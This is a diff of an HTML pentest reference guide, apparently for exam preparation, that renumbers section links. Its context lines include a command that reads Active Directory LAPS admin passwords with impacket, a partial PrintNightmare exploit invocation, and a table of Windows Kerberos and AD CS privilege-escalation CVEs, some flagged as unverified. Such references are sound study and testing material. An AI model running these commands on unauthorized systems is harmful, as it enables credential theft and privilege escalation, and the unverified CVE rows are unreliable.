@@ -997,7 +997,7 @@ Does the current principal have delegated read rights?
 </code></pre>
 <p>Do not assume "LAPS exists" means the current user can read the
 password.</p>
-<pre class="ref-code"><code class="language-bash"># Runnable LAPS read (Kali) — the only LAPS command in this app lives in AD 7.6A:
+<pre class="ref-code"><code class="language-bash"># Runnable LAPS read (Kali) — the only LAPS command in this app lives in AD 7.6.1:
 # Precondition: the current identity must have delegated read rights on the
 # computer object's LAPS attribute — otherwise this returns nothing.
 impacket-GetLAPSPassword "$DOMAIN/$AUTH_USER" -dc-ip "$DC_IP"  # password prompt
@@ -1322,7 +1322,7 @@ python3 CVE-2021-1675.py "$DOMAIN/$AUTH_USER@$TARGET_HOST" -dc-ip "$DC_IP" "\\$L
 <tr><td>CVE-2026-62766</td><td>Windows Kerberos</td><td>7.0 · Aug 2026</td><td>LOCAL EoP, <b>double free</b>. Verify build vs the Aug 2026 rollup for your OS (per-OS KB — check MSRC). PoC status not recorded — check NVD.</td></tr>
 <tr><td>CVE-2026-27912</td><td>Windows Kerberos</td><td>8.0 · Sep 2026</td><td>"ResetNightmare" LOCAL EoP. Verify build vs Sep 2026 rollup; fixed build — check MSRC.</td></tr>
 <tr><td>CVE-2026-47288</td><td>Windows Kerberos</td><td><b>UNVERIFIED</b></td><td>Check adjacent-network prerequisites — adjacent = attacker on a network adjacent to the target (same subnet/VLAN), not internet-remote. No date, CVSS or fixed build found — check MSRC/NVD.</td></tr>
-<tr><td>CVE-2026-54121</td><td>AD CS</td><td>8.8 · Aug 2026</td><td>"Certighost" AD CS EoP. Check certificate-service configuration; see the §7.7B Certighost card in the AD file (04-active-directory.html). Fixed build — check MSRC.</td></tr>
+<tr><td>CVE-2026-54121</td><td>AD CS</td><td>8.8 · Aug 2026</td><td>"Certighost" AD CS EoP. Check certificate-service configuration; see the §7.7.2 Certighost card in the AD file (04-active-directory.html). Fixed build — check MSRC.</td></tr>
 <tr><td>CVE-2026-55001</td><td>Active Directory</td><td><b>UNVERIFIED</b></td><td>No description, CWE, date, affected/fixed build or check exists for this CVE in this file. Check MSRC/NVD before use; do not treat the row as a working path. <a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-55001" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-55001 ↗</a></td></tr>
 </tbody></table>
 <p>Primary sources:</p>
